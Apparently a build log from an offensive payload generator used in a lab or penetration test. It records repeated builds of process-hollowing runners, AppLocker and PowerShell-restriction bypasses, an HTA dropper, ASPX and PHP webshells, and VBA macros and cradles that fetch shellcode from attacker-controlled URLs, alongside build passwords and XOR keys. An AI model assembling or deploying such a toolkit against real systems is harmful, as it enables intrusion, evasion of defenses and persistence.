+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.208) — hta_dropper.hta (PATCHED, IP: 192.168.45.208, port: 8080)
+  [OK]   Copying ASPX Webshell .aspx (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.208, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — delivery/vba_xor_download.vba (2076 bytes); delivery/sc.xor (103935 bytes); XOR key: &H46; URL: http://192.168.45.208:8080/sc.xor
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.208, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — delivery/encrypted.bin (103936 bytes), delivery/keydata.txt
+=== BUILD 2026-05-17 09:26:27 ===
+IP:        192.168.45.208
+Password:  sry1bWdl2QmcKcqSWY0quQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.208) — hta_dropper.hta (PATCHED, IP: 192.168.45.208, port: 8080)
+  [OK]   Copying ASPX Webshell .aspx (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.208, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H90; URL: http://192.168.45.208:8080/sc.xor
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.208, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 15:29:31 ===
+IP:        192.168.45.174
+Password:  PjcuWBJSy-0GW62I_ZW7XQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [FAIL] Copying ASPX Webshell .aspx (no IP patching needed) — template not found: /payloads/webshells/cmd_webshell.aspx
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H1E; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 15:48:42 ===
+IP:        192.168.45.174
+Password:  ZcMcBXs-g5B6h4WQjZTh7Q
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 9,10
+Payloads:
+  [OK]   Copying p0wny_shell.php — interactive Linux/PHP terminal (standalone) (verbatim, no patching) — p0wny_shell.php (20321 bytes, verbatim copy)
+  [OK]   Copying p0wny_shell.aspx — interactive Windows/IIS terminal (standalone) (verbatim, no patching) — p0wny_shell.aspx (22050 bytes, verbatim copy)
+=== BUILD 2026-05-25 15:49:09 ===
+IP:        192.168.45.174
+Password:  bka_kWrrNhbeQaMniv2VsA
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [FAIL] Copying cmd_webshell.aspx — basic one-shot ?cmd= param (no IP patching needed) — template not found: /payloads/webshells/cmd_webshell.aspx
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &HBB; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying p0wny_shell.php — interactive Linux/PHP terminal (standalone) (verbatim, no patching) — p0wny_shell.php (20321 bytes, verbatim copy)
+  [OK]   Copying p0wny_shell.aspx — interactive Windows/IIS terminal (standalone) (verbatim, no patching) — p0wny_shell.aspx (22050 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 16:20:08 ===
+IP:        192.168.45.174
+Password:  DQlfGiGUAG9lLbBigZ6fMg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [FAIL] Copying cmd_webshell.aspx — basic one-shot ?cmd= param (no IP patching needed) — template not found: /payloads/webshells/cmd_webshell.aspx
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H07; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying p0wny_shell.php — interactive Linux/PHP terminal (standalone) (verbatim, no patching) — p0wny_shell.php (20321 bytes, verbatim copy)
+  [OK]   Copying p0wny_shell.aspx — interactive Windows/IIS terminal (standalone) (verbatim, no patching) — p0wny_shell.aspx (22050 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 16:22:32 ===
+IP:        192.168.45.174
+Password:  _YzQwBTbyCiVc2gWiXQzuA
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying cmd_webshell.aspx — basic one-shot ?cmd= param (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H18; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying p0wny_shell.php — interactive Linux/PHP terminal (standalone) (verbatim, no patching) — p0wny_shell.php (20321 bytes, verbatim copy)
+  [OK]   Copying p0wny_shell.aspx — interactive Windows/IIS terminal (standalone) (verbatim, no patching) — p0wny_shell.aspx (22050 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 16:35:15 ===
+IP:        192.168.45.174
+Password:  pKj81DUgHgTj7cAt5kFXvg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying cmd_webshell.aspx — basic one-shot ?cmd= param (no IP patching needed) — cmd_webshell.aspx (894 bytes, no IP patching)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H03; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying p0wny_shell.php — interactive Linux/PHP terminal (standalone) (verbatim, no patching) — p0wny_shell.php (20321 bytes, verbatim copy)
+  [OK]   Copying p0wny_shell.aspx — interactive Windows/IIS terminal (standalone) (verbatim, no patching) — p0wny_shell.aspx (9695 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 22:11:07 ===
+IP:        192.168.45.174
+Password:  MalJ4_WF9NpM7qDCmdsFdw
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H69; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-05-25 22:31:48 ===
+IP:        192.168.45.174
+Password:  uui6TB8hwT4X6uUcN9QtGw
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &HDF; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-06-01 12:30:37 ===
+IP:        192.168.45.174
+Password:  24LgJTnO3O62gfqeColLYg
+HTTP:      8080
+Shellcode: /input/agent.bin (94719 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (105984 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (102400 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 94720-byte payload embedded, 510172 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (94719 bytes); XOR key: &H75; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (94720 bytes), keydata.txt
+=== BUILD 2026-06-02 16:24:17 ===
+IP:        192.168.45.174
+Password:  BN4bEr_9b3qLvQyNY0lk2g
+HTTP:      8080
+Shellcode: /input/agent.bin (94719 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (105984 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (102400 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 94720-byte payload embedded, 510172 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (94719 bytes); XOR key: &HC7; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (94720 bytes), keydata.txt
+=== BUILD 2026-06-02 16:24:32 ===
+IP:        192.168.45.174
+Password:  w4jPCWaMXF-nAFPy-O66hQ
+HTTP:      8080
+Shellcode: /input/agent.bin (94719 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (105984 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (102400 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 94720-byte payload embedded, 510172 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (94719 bytes); XOR key: &H1E; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (94720 bytes), keydata.txt
+=== BUILD 2026-06-02 17:33:00 ===
+IP:        192.168.45.174
+Password:  dybEDQarCpmNZWUc4O0tqg
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H23; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-06-02 17:34:17 ===
+IP:        192.168.45.174
+Password:  MqLRyMCeFsWQEZlX6NvK3w
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H71; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-06-02 18:13:10 ===
+IP:        192.168.45.174
+Password:  rtOewMyQqVf6eYYa38a7QQ
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &H80; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Building vba_schtask_runner.vba — Scheduled task COM persistence, ASR-proof (downloads + runs .exe independently of Word) — vba_schtask_runner.vba (1434 bytes); EXE: 05_aes_process_hollowing.exe; URL: http://192.168.45.174:8080/05_aes_process_hollowing.exe
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-06-03 10:37:00 ===
+IP:        192.168.45.174
+Password:  b4uUMHnsUV7QgVsvkBTM3A
+HTTP:      8080
+Shellcode: /input/agent.bin (103935 bytes)
+Selection: 1,2,3,4,5,6,7,8,9,10
+Payloads:
+  [OK]   Building Process Hollowing .exe — 05_aes_process_hollowing.exe (115200 bytes)
+  [OK]   Building Basic Runner .exe — 06_aes_basic_runner.exe (111616 bytes)
+  [OK]   Building AppLocker Bypass .csproj (SHELLCODE mode, self-contained) — applocker_msbuild.csproj (SHELLCODE mode, 103936-byte payload embedded, 559133 bytes total)
+  [OK]   Building CLM Bypass .csproj (CLEAN cradle, FullLanguage runspace) — clm_bypass_msbuild.csproj (CLEAN cradle, 1847 bytes)
+  [OK]   Patching HTA Dropper .hta (IP: 192.168.45.174) — hta_dropper.hta (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Copying basic.aspx — URL one-shot ?cmd= shell (browser-friendly) (verbatim, no patching) — basic.aspx (2657 bytes, verbatim copy)
+  [OK]   Patching InstallUtil Bypass .cs (IP: 192.168.45.174, source only) — installutil_bypass.cs (821 bytes, source only — compile on target with csc.exe)
+  [OK]   Building vba_xor_download.vba — XOR download + inline shellcode (PROVEN WORKING) (HTTP XOR fetch -> inline shellcode) — vba_xor_download.vba (2076 bytes); sc.xor (103935 bytes); XOR key: &HFE; URL: http://192.168.45.174:8080/sc.xor
+  [OK]   Copying interactive.aspx — p0wny-style AJAX terminal (browser-friendly) (verbatim, no patching) — interactive.aspx (10724 bytes, verbatim copy)
+  [OK]   Building vba_schtask_runner.vba — Scheduled task COM persistence, ASR-proof (downloads + runs .exe independently of Word) — vba_schtask_runner.vba (1434 bytes); EXE: 05_aes_process_hollowing.exe; URL: http://192.168.45.174:8080/05_aes_process_hollowing.exe
+  [OK]   Patching ps_runner_cradle.ps1 — ps_runner_cradle.ps1 (PATCHED, IP: 192.168.45.174, port: 8080)
+  [OK]   Writing encrypted.bin + keydata.txt — encrypted.bin (103936 bytes), keydata.txt
+=== BUILD 2026-06-05 16:38:25 ===
+IP:        192.168.45.224
+Password:  us0JvW7ar2dEJ8kciO01gg
+HTTP:      80
+Shellcode: /input/agent.bin (103935 bytes)
